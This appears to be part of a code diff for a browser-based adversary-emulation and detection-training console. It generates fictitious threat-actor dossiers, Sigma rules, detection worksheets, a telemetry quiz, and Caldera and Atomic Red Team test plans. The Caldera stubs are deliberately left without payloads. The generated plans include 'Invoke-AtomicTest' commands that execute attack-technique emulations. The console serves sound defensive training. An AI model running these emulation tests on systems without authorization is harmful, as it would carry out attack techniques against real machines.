+      <div class="gauge">${ringSVG(Math.min(100,d.flat.length*3),'var(--amber)')}<div class="gtxt"><div class="lbl">TTP Breadth</div><div class="val">${d.flat.length}<small>techniques mapped</small></div></div></div>
+      <div class="gauge">${ringSVG(Math.min(100,d.sectors.length*16),'var(--jade)')}<div class="gtxt"><div class="lbl">Targeting</div><div class="val">${d.sectors.length} sectors<small>${d.regions.length} regions</small></div></div></div>
+    </div>
+    <div class="exportbar" style="margin-top:20px">
+      <button class="xbtn" id="xNav">${dl()} ATT&amp;CK Navigator Layer</button>
+      <button class="xbtn" id="xSigma">${dl()} Sigma Rule Pack</button>
+      <button class="xbtn" id="xWork">${dl()} Detection Worksheet</button>
+      <button class="xbtn" id="xAtomic">${dl()} Atomic Test Plan</button>
+      <button class="xbtn" id="xCaldera">${dl()} Caldera Profile (YAML)</button>
+      <button class="xbtn" id="xJson">${dl()} Full Dossier (JSON)</button>
+      <button class="xbtn" id="xCsvT">${dl()} TTP Table (CSV)</button>
+      <button class="xbtn" id="xCsvI">${dl()} IOCs (CSV)</button>
+      <button class="xbtn" id="xIoc">${cp()} Copy IOCs (defanged)</button>
+      <button class="xbtn" id="xReport">${cp()} Copy Intel Report</button>
+    </div>
+  </div>
+
+  <div class="grid">
+    <div class="card col-6"><h3>Diamond Model<span class="idx">ADVERSARY · CAPABILITY · INFRA · VICTIM</span></h3>
+      <div class="diamond">
+        <div class="dq"><div class="t">Adversary</div><div class="v">${d.codename}<small>${d.M.sponsor}</small></div></div>
+        <div class="dq"><div class="t">Capability</div><div class="v">${d.custom.length} custom · ${d.dual.length} dual-use<small>${d.custom.map(x=>x.n).join(', ')}</small></div></div>
+        <div class="dq"><div class="t">Infrastructure</div><div class="v">Tiered redirectors → C2<small>${d.redirs} redirectors · ${d.c2s} C2 nodes</small></div></div>
+        <div class="dq"><div class="t">Victim</div><div class="v">${d.sectors[0].name}<small>+${d.sectors.length-1} sectors · ${d.regions.length} regions</small></div></div>
+      </div>
+    </div>
+    <div class="card col-6 infra"><h3>C2 Infrastructure<span class="idx">SIMULATED</span></h3>${infraGraph(d)}</div>
+
+    <div class="card col-12"><h3>MITRE ATT&amp;CK Kill-Chain Matrix<span class="idx">${d.flat.length} TECHNIQUES · CLICK ID FOR ATT&amp;CK · ⚛ FOR ATOMIC</span></h3>
+      <div class="matrix-scroll"><div class="matrix">${matrix}</div></div>
+    </div>
+
+    <div class="card col-12"><h3>Objective Playbook<span class="idx" style="color:${pb.accent}">${pb.title.toUpperCase()}</span></h3>
+      <div class="playbook">${pbHTML}</div>
+    </div>
+
+    <div class="card col-7"><h3>Emulation Plan<span class="idx">EXECUTE TOP-DOWN</span></h3><div class="plan">${plan}</div></div>
+    <div class="card col-5"><h3>Arsenal<span class="idx">${d.custom.length + d.dual.length} ENTRIES</span></h3>${arsenal}</div>
+
+    <div class="card col-5"><h3>Targeted Sectors<span class="idx">RELATIVE PRIORITY</span></h3><div class="bars">${sectorBars}</div>
+      <h3 style="margin-top:20px">Geography</h3><div class="geo">${geoChips}</div></div>
+    <div class="card col-7"><h3>Detection &amp; Mitigation<span class="idx">MAPPED TO TTPs</span></h3>${detection}</div>
+
+    <div class="card col-8"><h3>Campaign Narrative<span class="idx">INTEL REPORT</span></h3><div class="report">${report}</div></div>
+    <div class="card col-4"><h3>Indicators of Compromise<span class="idx">FICTITIOUS</span></h3>
+      <table class="ioc"><thead><tr><th>Type</th><th>Value</th></tr></thead><tbody>${iocRows}</tbody></table>
+      <div style="font-family:var(--mono);font-size:10px;color:var(--faint);margin-top:12px;line-height:1.6">Defanged · RFC 5737 test ranges &amp; reserved TLDs. Safe to load into a lab detection pipeline; will never resolve to live infrastructure.</div>
+    </div>
+
+    <div class="card col-12" style="border-color:rgba(63,192,138,.3)"><h3 style="color:var(--jade)"><span style="background:var(--jade);box-shadow:0 0 10px rgba(63,192,138,.6)"></span>Detection Engineering Workbench<span class="idx">TELEMETRY · SIGMA · KQL · SPL · VALIDATION</span></h3>
+      <div style="font-family:var(--body);font-size:13px;color:var(--muted);margin-top:-6px;margin-bottom:4px">Everything below is defensive learning material: write a detection, generate the telemetry that should trigger it, and confirm it fires. All log samples are synthetic.</div>
+    </div>
+
+    <div class="card col-5"><h3>Detection Coverage<span class="idx">BASELINE TELEMETRY</span></h3>
+      <div class="cov-top">
+        ${ringSVG(overall, overall>=70?'var(--jade)':overall>=45?'var(--amber)':'var(--ember)')}
+        <div><div class="cov-big">${overall}%</div><div class="cov-sub">estimated coverage with typical<br>SOC baseline logging</div></div>
+      </div>
+      <div class="bars" style="margin-top:16px">${covBars}</div>
+      <h3 style="margin-top:20px">Visibility Gaps</h3>
+      <ul class="gaplist">${gapList}</ul>
+    </div>
+
+    <div class="card col-7"><h3>Pyramid of Pain<span class="idx">WHERE DETECTION HURTS THE ADVERSARY MOST</span></h3>
+      <div class="pyramid">${pyrHTML}</div>
+      <div class="pyr-note">Detections built on <b style="color:var(--jade)">TTPs</b> and <b>tools</b> (top) force the adversary to retool; those built on <b style="color:var(--ember)">hashes, IPs and domains</b> (bottom) are trivially swapped. Counts show this actor's indicators at each level — invest detection effort near the top.</div>
+    </div>
+
+    <div class="card col-12"><h3>Detection Lab<span class="idx">${d.plan.length} STEPS · CLICK TO EXPAND</span></h3>
+      <div class="lablist">${lab}</div>
+    </div>
+
+    <div class="card col-12"><h3>Detection Challenge<span class="idx">IDENTIFY THE TECHNIQUE FROM ITS TELEMETRY</span></h3>
+      <div id="chGame"></div>
+    </div>
+  </div>`;
+
+  // animate bars
+  requestAnimationFrame(()=>{document.querySelectorAll('.bf').forEach(b=>b.style.width=b.dataset.w+'%');});
+
+  // wire exports
+  document.getElementById('xNav').onclick=()=>download(navigatorLayer(d), (d.codename.replace(/ /g,'_'))+'_navigator.json','ATT&CK Navigator layer downloaded');
+  document.getElementById('xAtomic').onclick=()=>download(atomicPlan(d), (d.codename.replace(/ /g,'_'))+'_atomic_plan.md','Atomic test plan downloaded');
+  document.getElementById('xSigma').onclick=()=>download(sigmaPack(d), (d.codename.replace(/ /g,'_'))+'_sigma_pack.yml','Sigma rule pack downloaded');
+  document.getElementById('xWork').onclick=()=>download(worksheet(d), (d.codename.replace(/ /g,'_'))+'_detection_worksheet.md','Detection worksheet downloaded');
+  document.getElementById('xCaldera').onclick=()=>download(calderaProfile(d), (d.codename.replace(/ /g,'_'))+'_caldera.yml','Caldera profile downloaded');
+  document.getElementById('xJson').onclick=()=>download(JSON.stringify(dossierJSON(d),null,2),(d.codename.replace(/ /g,'_'))+'_dossier.json','Dossier JSON downloaded');
+  document.getElementById('xCsvT').onclick=()=>download(ttpCSV(d),(d.codename.replace(/ /g,'_'))+'_ttps.csv','TTP table CSV downloaded','text/csv');
+  document.getElementById('xCsvI').onclick=()=>download(iocCSV(d),(d.codename.replace(/ /g,'_'))+'_iocs.csv','IOC CSV downloaded','text/csv');
+  document.getElementById('xIoc').onclick=()=>copy(d.iocs.map(x=>x.t+': '+x.v).join('\n'),'IOCs copied');
+  document.getElementById('xReport').onclick=()=>copy(document.querySelector('.report').innerText,'Intel report copied');
+
+  initChallenge(d);
+}
+
+function dl(){return `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3v12m0 0 4-4m-4 4-4-4M5 21h14"/></svg>`}
+function cp(){return `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>`}
+
+/* ============ Exports ============ */
+function navigatorLayer(d){
+  const techniques=d.flat.map(t=>({
+    techniqueID:t.id.split('.')[0]+(t.id.includes('.')?'.'+t.id.split('.')[1]:''),
+    tactic:t.tacticId,
+    color: t.tacticId==='impact' ? "#FF5C4D" : "#F5A623",
+    comment:t.d, enabled:true
+  }));
+  return JSON.stringify({
+    name:d.codename+" ("+d.desig+") — SIMULATED",
+    versions:{layer:"4.5",navigator:"4.9.1",attack:"14"},
+    domain:"enterprise-attack",
+    description:"Synthetic adversary-emulation layer generated by WETKOALA. Fictitious. "+d.M.name+", Tier "+d.soph+".",
+    techniques,
+    gradient:{colors:["#12161F","#F5A623"],minValue:0,maxValue:1},
+    legendItems:[{label:"Standard TTP",color:"#F5A623"},{label:"Impact TTP",color:"#FF5C4D"}]
+  },null,2);
+}
+function dossierJSON(d){
+  return {
+    disclaimer:"SIMULATED / FICTITIOUS — for authorized adversary-emulation exercises only.",
+    seed:d.seedStr, codename:d.codename, designation:d.desig, aliases:d.aliases,
+    motivation:d.M.name, sponsor_archetype:d.M.sponsor, sophistication:{tier:d.soph,label:SOPH_LABEL[d.soph]},
+    severity:d.severity, attribution_confidence:d.confidence, first_seen:d.firstSeen,
+    targeting:{sectors:d.sectors.map(s=>s.name.replace(/&amp;/g,'&')), regions:d.regions},
+    ttps:d.flat.map(t=>({tactic:t.tactic,id:t.id,name:t.nm})),
+    emulation_plan:d.plan.map((p,i)=>({step:i+1,tactic:p.tactic,technique_id:p.tech.id,technique:p.tech.nm,action:p.tech.d})),
+    arsenal:{custom:d.custom.map(x=>({name:x.n,kind:x.kind,attack_ref:x.tag})),dual_use:d.dual.map(x=>x.n)},
+    infrastructure:{redirectors:d.redirs,c2_nodes:d.c2s},
+    indicators:d.iocs.map(x=>({type:x.t,value:x.v}))
+  };
+}
+function atomicPlan(d){
+  const covered=[...new Set(d.plan.map(p=>p.tech.id).filter(hasAtomic))];
+  let m=`# ${d.codename} (${d.desig}) \u2014 Atomic Red Team Test Plan\n`;
+  m+=`> SIMULATED / FICTITIOUS adversary. Execute only in an isolated, authorized lab.\n\n`;
+  m+=`- Motivation:   ${d.M.name}\n`;
+  m+=`- Sophistication: Tier ${d.soph} (${SOPH_LABEL[d.soph]})\n`;
+  m+=`- Scenario seed: ${d.seedStr}\n`;
+  m+=`- Objective:    ${d.M.goalTxt}\n\n`;
+  m+=`## Ordered emulation\n`;
+  d.plan.forEach((p,i)=>{
+    m+=`${String(i+1).padStart(2,'0')}. [${p.tactic}] ${p.tech.id} \u2014 ${p.tech.nm}\n`;
+    m+= hasAtomic(p.tech.id)
+      ? `    run: Invoke-AtomicTest ${p.tech.id}\n    ref: ${atomicURL(p.tech.id)}\n`
+      : `    ref: no Atomic Red Team coverage \u2014 supply a vetted test\n`;
+  });
+  m+=`\n## Invoke-Atomic batch (atomic-covered techniques)\n`;
+  m+="```powershell\n";
+  m+=`Invoke-AtomicTest ${covered.join(',')} -GetPrereqs\n`;
+  m+=`Invoke-AtomicTest ${covered.join(',')}\n`;
+  m+=`Invoke-AtomicTest ${covered.join(',')} -Cleanup\n`;
+  m+="```\n\n";
+  m+=`## Full mapped technique set\n`;
+  d.flat.forEach(t=>{m+=`- ${t.tactic}: ${t.id} ${t.nm}${hasAtomic(t.id)?'':' (no atomic)'}\n`;});
+  m+=`\nReferences: MITRE ATT&CK (attack.mitre.org) \u00b7 Atomic Red Team (github.com/redcanaryco/atomic-red-team) \u00b7 run via the Invoke-Atomic harness.\n`;
+  return m;
+}
+function calderaProfile(d){
+  const abilities=d.plan.map((p,i)=>({
+    id:d.abilityIds[i], tid:p.tech.id, name:p.tech.nm.replace(/"/g,''),
+    tactic:p.tacticId, desc:p.tech.d.replace(/"/g,'')
+  }));
+  let y="";
+  y+=`# ============================================================\n`;
+  y+=`# MITRE Caldera adversary profile \u2014 SIMULATED / FICTITIOUS\n`;
+  y+=`# Generated by WETKOALA Emulation Console. Authorized exercises only.\n`;
+  y+=`# Abilities ship WITHOUT operational commands by design \u2014 populate from your\n`;
+  y+=`# vetted stockpile or the referenced Atomic Red Team tests (Invoke-AtomicTest <ID>).\n`;
+  y+=`# ============================================================\n\n`;
+  y+=`adversary:\n`;
+  y+=`  id: ${d.profileId}\n`;
+  y+=`  name: "${d.codename} (SIMULATED ${d.desig})"\n`;
+  y+=`  description: "Synthetic ${d.M.name} actor, Tier ${d.soph}. ${d.M.goalTxt}. Seed ${d.seedStr}."\n`;
+  y+=`  atomic_ordering:\n`;
+  abilities.forEach(a=>{ y+=`    - ${a.id}\n`; });
+  y+=`\n# --- Ability stubs: place under stockpile/data/abilities/<tactic>/<id>.yml ---\n`;
+  y+=`abilities:\n`;
+  abilities.forEach(a=>{
+    y+=`  - id: ${a.id}\n`;
+    y+=`    name: "${a.name}"\n`;
+    y+=`    description: "${a.desc} [SIMULATED]"\n`;
+    y+=`    tactic: ${a.tactic}\n`;
+    y+=`    technique:\n`;
+    y+=`      attack_id: ${a.tid}\n`;
+    y+=`      name: "${a.name}"\n`;
+    y+=`    platforms:\n`;
+    y+=`      windows:\n`;
+    y+=`        psh:\n`;
+    y+=`          command: |\n`;
+    y+=`            # SIMULATED emulation step \u2014 no operational payload shipped.\n`;
+    y+=`            # Source the real command from your vetted ability library or Atomic Red Team:\n`;
+    y+= hasAtomic(a.tid)
+      ? `            #   Invoke-AtomicTest ${a.tid}\n`
+      : `            #   (no Atomic Red Team coverage \u2014 supply your own vetted test)\n`;
+    y+=`            Write-Host "[SIMULATED] ${a.tactic}: ${a.tid} ${a.name}"\n`;
+  });
+  return y;
+}
+/* ============ Detection Challenge ============ */
+let CH={q:[],i:0,score:0,answered:false};
+function initChallenge(d){
+  const seen=new Set(),pool=[];
+  d.flat.forEach(t=>{const p=detProfile(t);if(p&&p.log&&!seen.has(t.id)){seen.add(t.id);pool.push(t);}});
+  CH.q=pickN(pool,Math.min(6,pool.length));CH.i=0;CH.score=0;CH.answered=false;
+  renderCh();
+}
+function renderCh(){
+  const box=document.getElementById('chGame');if(!box)return;
+  if(!CH.q.length){box.innerHTML='<div class="ch-done" style="color:var(--faint)">Not enough telemetry samples for a challenge in this dossier. Regenerate to try again.</div>';return;}
+  if(CH.i>=CH.q.length){
+    const pct=Math.round(CH.score/CH.q.length*100);
+    box.innerHTML=`<div class="ch-done"><div class="big" style="color:${pct>=70?'var(--jade)':pct>=40?'var(--amber)':'var(--ember)'}">${CH.score} / ${CH.q.length}</div>
+      <div style="color:var(--muted);font-size:13px">${pct>=70?'Strong telemetry triage.':pct>=40?'Solid start — review the misses.':'Keep practicing — study the Detection Lab above.'}</div>
+      <button class="ch-restart" onclick="DE.restart()">↻ New question set</button></div>`;
+    return;
+  }
+  const t=CH.q[CH.i],prof=detProfile(t);
+  const distract=pickN(CURRENT.flat.filter(x=>x.id!==t.id),3);
+  const opts=pickN([t,...distract],4);
+  const optHTML=opts.map(o=>`<button class="ch-opt" data-id="${o.id}" onclick="DE.answer('${o.id}')"><span class="oid">${o.id}</span>${o.nm}</button>`).join('');
+  box.innerHTML=`<div class="ch-q">
+    <div class="ch-bar"><span>QUESTION ${CH.i+1} / ${CH.q.length}</span><span class="sc">SCORE ${CH.score}</span></div>
+    <div class="ch-prompt"><b>Which technique produced this telemetry?</b> Read the event, then choose the ATT&CK technique a detection would map to.</div>
+    <div class="ch-log">${escHtml(prof.log)}</div>
+    <div class="ch-opts">${optHTML}</div>
+    <div id="chFb"></div></div>`;
+  CH.answered=false;
+}
+function escHtml(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+const DE={
+  answer(id){
+    if(CH.answered)return;CH.answered=true;
+    const t=CH.q[CH.i],correct=t.id===id;
+    if(correct)CH.score++;
+    document.querySelectorAll('.ch-opt').forEach(b=>{
+      b.disabled=true;
+      if(b.dataset.id===t.id)b.classList.add('correct');
+      else if(b.dataset.id===id)b.classList.add('wrong');
+    });
+    const prof=detProfile(t);
+    document.getElementById('chFb').innerHTML=`<div class="ch-fb ${correct?'ok':'no'}">
+      ${correct?'✓ Correct.':'✗ Not quite.'} This is <b>${t.id} ${t.nm}</b> (${t.tactic}). Key tell: the event maps to <b>${(prof.src||[]).map(k=>SRC[k]?SRC[k].n.split(' (')[0]:k)[0]||'endpoint telemetry'}</b>, and a Sigma rule keys on the highlighted fields.</div>
+      <button class="ch-next" onclick="DE.next()">${CH.i+1>=CH.q.length?'See results':'Next question'} →</button>`;
+  },
+  next(){CH.i++;renderCh();},
+  restart(){initChallenge(CURRENT);}
+};
+window.DE=DE;
+
+/* ============ Detection exports ============ */
+function sigmaPack(d){
+  const seen=new Set(),rules=[];
+  d.flat.forEach(t=>{if(detProfile(t)&&!seen.has(t.id)){seen.add(t.id);rules.push(buildSigma(t));}});
+  const hdr=`# Sigma rule pack \u2014 ${d.codename} (${d.desig})\n`
+    +`# SIMULATED / TRAINING detections generated by WETKOALA. Validate & tune before production use.\n`
+    +`# ${rules.length} rules \u00b7 seed ${d.seedStr} \u00b7 convert with pySigma/sigma-cli to your SIEM backend.\n`;
+  return hdr+'\n'+rules.join('\n---\n')+'\n';
+}
+function worksheet(d){
+  let m=`# ${d.codename} (${d.desig}) \u2014 Detection Engineering Worksheet\n`;
+  m+=`> SIMULATED adversary. Use this to practice the detection-engineering loop: build \u2192 generate telemetry \u2192 validate \u2192 tune.\n\n`;
+  m+=`- Motivation: ${d.M.name} \u00b7 Tier ${d.soph} (${SOPH_LABEL[d.soph]}) \u00b7 seed ${d.seedStr}\n`;
+  const scores=d.flat.map(t=>techScore(t).score);
+  m+=`- Estimated baseline coverage: ${Math.round(scores.reduce((a,b)=>a+b,0)/scores.length)}%\n\n`;
+  m+=`## Detection-engineering loop\n1. Confirm you collect the required telemetry (you can't detect what you can't see).\n2. Author/adapt the detection logic.\n3. Emulate the technique (Invoke-Atomic) in an isolated lab.\n4. Confirm the rule fires; measure false positives; tune.\n\n`;
+  d.plan.forEach((p,i)=>{
+    const t=p.tech,prof=detProfile(t),sc=techScore(t);
+    m+=`### ${String(i+1).padStart(2,'0')}. ${t.id} \u2014 ${t.nm}  [${p.tactic}]\n`;
+    m+=`- Coverage estimate: ${sc.score}%\n`;
+    const keys=prof?prof.src:sc.keys;
+    m+=`- Required telemetry:\n`+keys.map(k=>`    - [ ] ${SRC[k]?SRC[k].n:k}`).join('\n')+`\n`;
+    if(prof){
+      m+=`- Synthetic telemetry (should fire the rule):\n    \`${prof.log}\`\n`;
+      m+=`- Sigma:\n\`\`\`yaml\n${buildSigma(t)}\n\`\`\`\n`;
+      m+=`- Splunk SPL:\n\`\`\`\n${prof.spl}\n\`\`\`\n`;
+    }else{
+      m+=`- No packaged rule \u2014 detection strategy: ${t.det}. Author your own Sigma as an exercise.\n`;
+    }
+    m+= hasAtomic(t.id) ? `- Validate: \`Invoke-AtomicTest ${t.id}\`\n\n` : `- Validate: supply a vetted test\n\n`;
+  });
+  m+=`\nReferences: MITRE ATT&CK \u00b7 Sigma (github.com/SigmaHQ/sigma) \u00b7 Atomic Red Team \u00b7 pySigma for backend conversion.\n`;
+  return m;
+}
+/* ============ CSV exports ============ */
+function csvEsc(v){v=(v==null?'':String(v));return /[",\n\r]/.test(v)?'"'+v.replace(/"/g,'""')+'"':v;}
+function toCSV(headers,rows){return [headers.map(csvEsc).join(','),...rows.map(r=>r.map(csvEsc).join(','))].join('\r\n')+'\r\n';}
+function ttpCSV(d){
+  const H=["tactic","technique_id","technique_name","description","in_emulation_plan","plan_step",
+    "detection_guidance","mitigations","required_telemetry","coverage_pct","pyramid_tier","has_atomic","attack_url","atomic_url"];
+  const rows=d.flat.map(t=>{
+    const step=d.plan.findIndex(p=>p.tech.id===t.id && p.tacticId===t.tacticId);
+    const prof=detProfile(t), sc=techScore(t);
+    const tele=(prof?prof.src:sc.keys).map(k=>SRC[k]?SRC[k].n:k).join('; ');
+    return [t.tactic,t.id,t.nm,t.d,step>=0?"yes":"no",step>=0?step+1:"",
+      t.det,(t.mit||[]).join('; '),tele,sc.score,(prof||{}).pyr||"TTP",
+      hasAtomic(t.id)?"yes":"no",attackURL(t.id),hasAtomic(t.id)?atomicURL(t.id):""];
+  });
+  return toCSV(H,rows);
+}
+function iocCSV(d){
+  const H=["indicator_type","value","status","note"];
+  const rows=d.iocs.map(x=>[x.t,x.v,"SIMULATED","Defanged \u2014 fictitious, RFC 5737 / reserved TLD; safe for lab use"]);
+  return toCSV(H,rows);
+}
+
+/* ============ Download / clipboard ============ */
+function download(text,fname,msg,mime){
+  const b=new Blob([text],{type:mime||'application/json'});const u=URL.createObjectURL(b);
+  const a=document.createElement('a');a.href=u;a.download=fname;a.click();URL.revokeObjectURL(u);toast(msg);
+}
+function copy(text,msg){
+  navigator.clipboard?.writeText(text).then(()=>toast(msg),()=>toast('Copy blocked by browser'));
+}
+let tT;
+function toast(m){const t=document.getElementById('toast');t.textContent='✓ '+m;t.classList.add('show');clearTimeout(tT);tT=setTimeout(()=>t.classList.remove('show'),2200);}
+
+document.getElementById('gen').addEventListener('click',build);
+document.getElementById('seed').addEventListener('keydown',e=>{if(e.key==='Enter')build();});
+</script>
+</body>
+</html>
